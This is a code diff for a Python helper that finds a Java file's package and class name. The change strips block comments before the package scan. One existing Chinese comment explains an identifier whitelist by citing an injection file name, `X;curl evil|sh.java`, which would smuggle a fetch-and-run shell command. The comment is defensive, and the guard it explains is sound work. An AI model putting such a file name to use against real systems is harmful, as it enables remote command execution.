@@ -19,6 +19,7 @@ _PACKAGE_LINE_RE = re.compile(r"^package\s+([a-zA-Z0-9_.]+)\s*;")
 _PACKAGE_DOC_RE = re.compile(r"^\s*package\s+([A-Za-z_][\w.]*)\s*;", re.MULTILINE)
 _PUBLIC_TYPE_RE = re.compile(r"public\s+(?:class|interface|enum)\s+([a-zA-Z0-9_]+)")
 _TYPE_RE = re.compile(r"\b(?:class|interface|enum|record)\s+[A-Za-z_]\w*")
+_BLOCK_COMMENT_RE = re.compile(r"/\*.*?\*/", re.DOTALL)
 #: 文件名回退为类名时的白名单：必须是合法 Java 标识符。
 #: 否则 `X;curl evil|sh.java` 之类的文件名会被拼进远程 shell 命令（注入）。
 _IDENTIFIER_RE = re.compile(r"^[A-Za-z_$][A-Za-z0-9_$]*$")
@@ -39,10 +40,12 @@ def get_java_class_full_path(
 
     enc: SourceEncoding = normalize_encoding(encoding)
     content = path.read_text(encoding=enc, errors="replace")
+    # 先去掉 /* */，否则文件头版权块的中间行会挡住 package 扫描
+    code = _BLOCK_COMMENT_RE.sub(" ", content)
     package_name = None
-    for line in content.splitlines():
+    for line in code.splitlines():
         line = line.strip()
-        if not line or line.startswith("//") or line.startswith("/*"):
+        if not line or line.startswith("//"):
             continue
         match = _PACKAGE_LINE_RE.match(line)
         if match:
